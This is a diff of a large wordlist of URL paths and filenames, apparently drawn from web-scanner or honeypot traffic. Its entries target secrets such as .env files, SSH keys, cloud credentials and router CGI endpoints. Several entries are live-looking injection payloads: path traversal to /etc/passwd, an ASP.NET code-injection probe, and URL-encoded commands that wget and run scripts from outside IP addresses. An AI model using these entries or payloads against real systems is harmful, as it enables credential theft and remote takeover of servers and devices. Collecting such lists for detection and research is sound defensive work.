@@ -42,10 +42,10 @@ public
 laravel
 backend
 aws
+v1
 .env.staging
 dev
 robots.txt
-v1
 credentials
 .env.dev
 .env.example
@@ -59,12 +59,12 @@ v2
 env
 frontend
 core
-secrets.yaml
 bin
-assets
 cgi-bin
-.env.prod
+secrets.yaml
+assets
 .%2e
+.env.prod
 .env.save
 server
 get
@@ -131,32 +131,32 @@ settings
 uploads
 project
 dashboard
+images
 js
 .gitlab-ci.yml
-images
 services
 RDWeb
 secrets.yml
 credentials.json
 main
+actuator
 database.sql
 site
 settings.json
 application.yml
-actuator
 administrator
-secrets.json
 user
+secrets.json
 dump.sql
 new
 terraform.tfstate
 docker-compose.yaml
 error.log
+local
 debug.log
 media
 appsettings.json
 docs
-local
 backup.sql
 test.php
 .env.testing
@@ -299,20 +299,20 @@ update
 .env:80
 id_rsa
 console
+sh
 .npmrc
 scripts
 .env.swp
 phpmyadmin
-sh
 _next
 manage
+HNAP1
 account
 backups
 css
 sftp.json
 wp-config.php.old
 root
-HNAP1
 about
 login.cgi
 modules
@@ -384,14 +384,17 @@ index
 packages
 Jenkinsfile
 development
+containers
 id_ed25519
 master
+register
 .EnV
 aab9
 api.ipinfo.io:443
 current
 mysql
 refs
+routes
 swagger.json
 workspace
 %2egit
@@ -401,7 +404,6 @@ drupal
 icanhazip.com:443
 proc
 pub
-register
 resources
 wp-config.php~
 .conda
@@ -414,7 +416,6 @@ evox
 @vite
 aws.json
 bdd
-containers
 master.key
 wp-login.php
 .env.qa
@@ -430,12 +431,13 @@ sitecore
 wp
 zend
 cron
-routes
 yii
 .env.tmp
 .env.txt
 :%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Headers(%E2%80%9CX-NemesIIS%E2%80%9D)=%E2%80%9C41c8437c%E2%80%9D%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'41c8437c
 environments
+goform
+luci
 sra_{BA195980-CD49-458b-9E23-C84EE0ADCD75}
 terraform.tfstate.backup
 %252eenv
@@ -449,8 +451,10 @@ wp-config.php.orig
 .env.test.local
 .netrc
 Current
+GponForm
 app.php
 config.yaml
+diag_Form
 ecp
 exporttool
 heads
@@ -468,9 +472,7 @@ wordpress
 .%65%6e%76
 .circleci
 7
-GponForm
 bootstrap
-diag_Form
 ec
 include
 task
@@ -512,7 +514,6 @@ api-docs
 common
 formLogin
 login.esp
-luci
 main.js
 .env-example
 .env.aws
@@ -526,7 +527,6 @@ redirect.php
 @id
 application.ini
 environment
-goform
 id_dsa
 lang
 live
@@ -623,6 +623,7 @@ Dashboard.jspa
 admin-ajax.php
 amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f
 cmdb
+code
 config.php.old
 config.php~
 ecosystem.config.js
@@ -646,6 +647,7 @@ wsman
 x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_18da414ab5fbd672
 xmlrpc.php
 ..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
+;stok=
 Dockerfile
 Public
 ReportServer
@@ -660,7 +662,6 @@ amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee
 app.json
 application-prod.yml
 audio
-code
 constants%2ejs
 deploy.yml
 deployment
@@ -793,6 +794,7 @@ rails
 reports
 rpc
 secret
+setup.cgi
 sslvpn
 stripe
 symfony
@@ -818,10 +820,12 @@ config.inc.php.bak
 config.php.save
 configurations
 contact
+control
 develop
 ext-js
 firebase-adminsdk.json
 fw
+jobs
 local.py
 logfile
 main.yml
@@ -830,11 +834,11 @@ payment
 por
 production.db
 settings.env
-setup.cgi
 smtp.env
 sqlite.db
 sqlite3.db
 sslvpn_logon.shtml
+template
 wso
 x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6
 x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_f7103b643bc2143f
@@ -856,7 +860,6 @@ cloudflare
 common%2ejs
 config%2ejson
 config%2ephp
-control
 cp
 error
 exapi
@@ -864,9 +867,10 @@ feature
 helper
 icons
 jenkins
-jobs
 keys
 latest
+locale
+mainfunction.cgi
 nodeapi
 package-updates
 prelogin.esp
@@ -885,7 +889,6 @@ wlwmanifest.xml
 .env_production
 127.0.0.1:8099
 :%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-RCE:%E2%80%9D%20&%20HttpContext.Current.Request.Headers(%E2%80%9CX-NT%E2%80%9D)%20&%20%E2%80%9C:%E2%80%9D%20&%20System.Environment.MachineName)%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'2e8573d7
-;stok=
 PHPUnit
 WebServers.xml
 adm
@@ -932,7 +935,6 @@ r
 runtime-env.js
 schema.prisma
 stripe.env
-template
 terraform
 ubuntu
 views
@@ -978,6 +980,7 @@ en-US
 engine
 fedex
 firebase
+gateway
 iam
 id_rsa.pub
 index.do
@@ -1039,6 +1042,7 @@ data.sql
 database.json
 database.sqlite3
 databases.yml
+dns-query
 extlib
 favicon
 favicon-32x32.png
@@ -1056,7 +1060,6 @@ kcfinder
 kylin
 leafmailer2.8
 local.settings.json
-locale
 localhost
 manifest.json
 mftp
@@ -1197,7 +1200,6 @@ controllers
 database.php.bak
 dbconfig.php
 dev_grupo_total
-dns-query
 ecommerce
 env%2ejs
 env.prod.js
@@ -1205,6 +1207,7 @@ env.production.js
 example27-how-to-load-env
 export
 faxnew
+forum
 gcp
 graphiql
 helm
@@ -1241,6 +1244,7 @@ site-profile.json
 sphere1.png
 ssl
 utils
+validate
 vite
 vpnsvc
 webroot
@@ -1260,6 +1264,7 @@ Helpdesk.woa
 Kubernetes
 README.md
 WebObjects
+admin.cgi
 agents
 ajax
 anaconda
@@ -1306,12 +1311,12 @@ lcomernbootcamp
 libs
 locally
 login.js
-mainfunction.cgi
 mapi.a1net.online:443
 meta
 mm-plugin
 monitoring
 mysql.php
+nas_sharing.cgi
 nextjs
 nuxt
 nuxt.config.js
@@ -1335,7 +1340,6 @@ token
 transparentpix.gif
 two-factor-challenge
 ucs
-validate
 vertex.json
 vod_installer
 wallet.dat
@@ -1387,6 +1391,7 @@ __debug__
 _debug
 _nuxt
 accessTokens.json
+account_mgr.cgi
 addons
 administrateur
 allversions
@@ -1436,8 +1441,10 @@ dataSources.xml
 db.py
 dev-env
 development.log
+device.rsp
 dniapi
 dockers
+doh
 dompdf-master
 dotenv-editor
 e_detector
@@ -1499,7 +1506,6 @@ manual
 miin
 myaccount
 mysqlmanager
-nas_sharing.cgi
 nginx_status
 notifications
 org.geoserver.web.AboutGeoServerPage
@@ -1534,9 +1540,11 @@ progs
 projects
 publichtml
 putty.ppk
+pwn
 r-seenet
 radio
 repo
+resolve
 rm-logo_small.png
 runtime-config.js
 rust-backend
@@ -1560,6 +1568,7 @@ sqladmin
 sqlmanager
 ssi.cgi
 ssl.key
+start
 status.cgi
 status.php
 stub_status
@@ -1620,7 +1629,6 @@ _dev
 _netrc
 acme
 actions
-admin.cgi
 adminpanel
 agc
 alpha
@@ -1710,6 +1718,7 @@ kibana
 kubepi
 launchSettings.json
 lemonldap-ng-doc
+license
 litellm_config.yaml
 liveObjects
 live_env
@@ -1801,6 +1810,7 @@ $%28uname$%7BIFS%7D-n%29%7C%7Cwget$%7BIFS%7D-qO-$%7BIFS%7D-T$%7BIFS%7D4$%7BIFS%7
 **
 *.auto.tfvars
 .
+.%%32%65
 .amazonq
 .amplifyrc
 .bundle
@@ -1926,6 +1936,7 @@ api1
 api_source
 apiv1
 aplicacao
+apmcfgupload
 app-order-client
 app.js.map
 app.zip
@@ -1995,6 +2006,7 @@ context.xml
 contrib
 counterwallet
 craft
+create
 credentials.yaml
 cryo_project
 curso-styde
@@ -2012,14 +2024,12 @@ dependencies
 deployment-agent
 deportes
 dev.secret.exs
-device.rsp
 device_service
 devops
 django_app
 docker-elk
 document
 documentation
-doh
 dot_env
 dotfiles
 download.php
@@ -2057,7 +2067,6 @@ flask
 flask_app
 forminator
 forms
-forum
 forums
 geral
 get_access_token.json
@@ -2090,6 +2099,7 @@ jolokia-agent.properties
 js-plugin
 jupyter
 karma.conf.js
+keys-status
 keys.env
 known_hosts
 krisda
@@ -2175,7 +2185,6 @@ rabbitmq
 raphaelfonseca
 redis.conf
 remotes
-resolve
 revisao
 robomongo.json
 ruby
@@ -2200,6 +2209,7 @@ serverless%2eyaml
 serverless%2eyml
 service-worker.js
 servlet
+set_prohibiting
 settings%2ephp
 settings%2epy
 settings.ini
@@ -2215,7 +2225,6 @@ speed.cloudflare.com:443
 sqlnet.log
 stackato-pkg
 staging2
-start
 staticfiles
 stockapi
 strapi
@@ -2226,6 +2235,7 @@ superset_config.py
 svelte
 sw.js
 system.log
+systemCommand
 teacher
 test.env
 testdata
@@ -2234,6 +2244,7 @@ tmui
 todo-react
 token.json
 token_info.json
+totp
 tplus
 tuto_laravel
 twenty
@@ -2243,6 +2254,7 @@ umgebung
 uniteddatabasedevelopment
 unitedisposal
 urlmem-app
+user-backup-code
 user.cgi
 util
 v13.0
@@ -2408,7 +2420,6 @@ _phpinfo.php
 _phpmyadmin
 _phpmyadmin_
 a56f1a4933ad0bca
-account_mgr.cgi
 accounting
 acme_challenges
 action
@@ -2536,7 +2547,6 @@ fm
 font-icons
 frontendfinaltest
 fullchain.pem
-gateway
 gaukingo
 gemini
 gemini.config
@@ -2601,7 +2611,6 @@ lemonldap-ng-fr-doc
 letsencrypt
 library-backend-gql
 librechat.yaml
-license
 local-aws-info.json
 local.env
 local.yml
@@ -2614,6 +2623,7 @@ mailinabox
 mailjet
 main.html
 main.yaml
+manager_dev_ping_t
 manifest.webmanifest
 mariadb-test
 mcp.yaml
@@ -2880,6 +2890,7 @@ wp-file-manager
 wp-pma-mod
 www-data
 wwwroot.zip
+xwiki
 zmusic-frontend
 !.env
 %00.aws
@@ -2899,6 +2910,7 @@ zmusic-frontend
 %2esendgrid
 %2essh
 %2esvn
+%3b%77%67%65%74%20%2d%71%4f%20%2f%74%6d%70%2f%6c%20%68%74%74%70%3a%2f%2f%31%38%35%2e%32%34%32%2e%33%2e%31%30%33%2f%3b%73%68%20%2f%74%6d%70%2f%6c%3b
 %3bcd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+unknown4
 %64%65%66%61%75%6c%74
 *%2ecgi
@@ -3632,6 +3644,7 @@ Exercise%2eFrontend
 FETCH_HEAD
 FRONT
 FRONTEND
+Factory.cgi
 Gemfile
 GetAuthMethods
 GetPhpInfo.php
@@ -3654,6 +3667,7 @@ Logging
 Logs.php
 M1
 Machine
+Main
 Matrimony
 Media
 Misc
@@ -3683,12 +3697,14 @@ SENDGRID.ENV
 SSI
 Script.ashx
 Search.cgi
+SetIPTVCfg
 SetRemoteAccessCfg
 SetupConfig.xml
 ShArEd
 Shared
 Sistema-Clinico--com-Laravel-master
 Site
+SolrSearch
 StAgInG
 Stag
 Stage
@@ -3704,6 +3720,7 @@ Vendor
 Videos
 ViewUserInfo.php
 WS_FTP.LOG
+WlanNetworkRpm.htm
 WordPressCore
 WriteFacMac
 [chunk-name]%2e[hash]%2ejs
@@ -3837,6 +3854,7 @@ assert
 asset
 atasem
 atlinkweb
+aui
 auth.cgi
 auth_simple.php
 authentication.env
@@ -4012,6 +4030,7 @@ composer.auth.json
 concrete
 conf.d
 conf.env
+conf_mail.php
 config%2ebak
 config%2eenv
 config%2einc%2ephp
@@ -4292,6 +4311,7 @@ hammad
 handlers
 haproxy.cfg
 hash
+hax
 head
 hello-element
 hellopress
@@ -4397,7 +4417,6 @@ key.json
 key.txt
 keycloak-client-secret.json
 keys%2ejson
-keys-status
 khabir
 kibana.yml
 kinetech
@@ -4451,6 +4470,7 @@ log.log
 log4j.properties
 log_visitor
 login_policies.env
+loginok.html
 logistics
 logon.env
 logs.txt
@@ -4480,9 +4500,9 @@ main.aspx
 main.cfm
 main.env
 main.shtml
+maintenance
 makecvs.php
 manage.py
-manager_dev_ping_t
 mandrill_keys.env
 manifest.js
 mappings
@@ -4538,6 +4558,7 @@ nbdsye
 ncufresh15
 near
 nestjs
+netd
 netlify
 networkDiag.cgi
 new.env
@@ -4614,6 +4635,7 @@ pantheon.upstream.yml
 parameters.yaml
 partner
 passtastic
+password_change.cgi
 patronus.sfiec.org.br
 pay
 payment.env
@@ -4697,6 +4719,7 @@ project.env
 project.properties
 projeto
 proment
+protocol.csp
 protokolle
 protractor.conf.js
 proxy.php
@@ -4733,6 +4756,7 @@ readycloud_control.cgi
 recentservers.xml
 redemaisbrasil
 redoc
+refresh
 registration
 rekognition
 relvadossinteticos.com
@@ -4825,7 +4849,6 @@ services.yaml
 ses.json
 session.env
 setSysAdm
-set_prohibiting
 set_timezone
 sett
 settings.gradle
@@ -4937,6 +4960,7 @@ suite
 suitecrm
 summatest
 supermind
+supervisor
 svn
 svnserve.conf
 svpn
@@ -4983,17 +5007,18 @@ testphp.php
 tests.yaml
 tests.yml
 testxx.php
+text-inline.vm
 texting
 thinkphp
 threaddump
 time.php
 tj
+tmUnblock.cgi
 tmp.env
 tmp;rm$%7BIFS%7D-rf$%7BIFS%7Dwget.sh;wget$%7BIFS%7Dhttp:
 tmp;rm_DEFANGED%20wget.sh;wget%20http:
 topbrand
 topup
-totp
 touchlist_sync.cgi
 tox.ini
 tps
@@ -5015,6 +5040,7 @@ u
 uRTime-Support
 uSeRs
 uat
+ubus
 ui_config.properties
 umotion
 unail-server
@@ -5027,11 +5053,12 @@ upload.php
 upload.sh
 uploaded
 uploader
+upnp
 usbinteract.cgi
-user-backup-code
 user.env
 user.ini
 user.xml
+userRpm
 user_secrets.yml
 user_secrets.yml.old
 userfiles
